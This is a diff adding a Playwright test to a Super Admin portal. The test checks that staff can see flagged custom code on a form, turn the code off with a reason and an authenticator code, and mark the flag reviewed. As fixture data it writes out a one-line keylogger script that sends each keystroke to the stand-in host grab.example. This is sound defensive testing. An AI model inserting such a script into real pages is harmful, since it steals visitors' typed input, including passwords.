@@ -744,6 +744,69 @@ test.describe("Super Admin portal", () => {
     ).toBe("ops.sentry_test_sent");
   });
 
+  test("flagged custom code: staff see what matched and turn a form's code off (P2 spec 7)", async ({
+    page,
+  }) => {
+    const db = adminClient();
+    const { data: form } = await db
+      .from("forms")
+      .update({
+        custom_code: {
+          head: "",
+          bodyEnd:
+            '<script>document.addEventListener("keydown", e => fetch("https://grab.example/k?" + e.key))</script>',
+          afterSubmit: "",
+          allowedHosts: [],
+          useWorkspaceCode: true,
+        },
+      })
+      .eq("id", customerForm.formId)
+      .select("workspace_id")
+      .single();
+    await db.from("custom_code_flags").insert({
+      workspace_id: form!.workspace_id,
+      form_id: customerForm.formId,
+      part: "body_end",
+      pattern: "keylogger",
+      excerpt:
+        'document.addEventListener("keydown", e => fetch("https://grab.example/k?" + e.key))',
+    });
+
+    await signIn(page, owner);
+    const dialog = page.getByRole("dialog");
+    await portalNav(page).getByRole("link", { name: "Forms", exact: true }).click();
+    await page.getByRole("link", { name: /^Flagged code/ }).click();
+    const flags = page.getByRole("list", { name: "Flagged code" });
+    await expect(
+      flags.getByText("Reads typing and sends it to an unlisted site"),
+    ).toBeVisible();
+    await expect(flags.getByText(/grab\.example/)).toBeVisible();
+    await flags.getByRole("link", { name: "Customer survey" }).click();
+    await expect(page.getByRole("heading", { name: "Customer survey" })).toBeVisible();
+    await expect(page.getByText("Has its own code")).toBeVisible();
+
+    await page.getByRole("button", { name: "Turn custom code off…" }).click();
+    await dialog.getByLabel(/Reason/).fill("Keylogger in the body code");
+    await dialog.getByLabel("Authenticator code").fill(code(owner));
+    await dialog.getByRole("button", { name: "Turn custom code off" }).click();
+    await expect(page.getByText("Custom code is off.")).toBeVisible();
+    await expect(
+      page.getByRole("button", { name: "Turn custom code back on…" }),
+    ).toBeVisible();
+    const { data: after } = await db
+      .from("forms")
+      .select("custom_code_off_reason")
+      .eq("id", customerForm.formId)
+      .single();
+    expect(after?.custom_code_off_reason).toBe("Keylogger in the body code");
+
+    await flags.getByRole("button", { name: "Mark reviewed…" }).click();
+    await dialog.getByLabel(/What you found/).fill("Confirmed; code turned off");
+    await dialog.getByRole("button", { name: "Mark reviewed" }).click();
+    await expect(page.getByText("Marked reviewed.")).toBeVisible();
+    await expect(page.getByText(/Nothing flagged/)).toBeVisible();
+  });
+
   test("AI: spend and settings; a change goes through an approval", async ({ page }) => {
     await signIn(page, owner);
     const nav = portalNav(page);
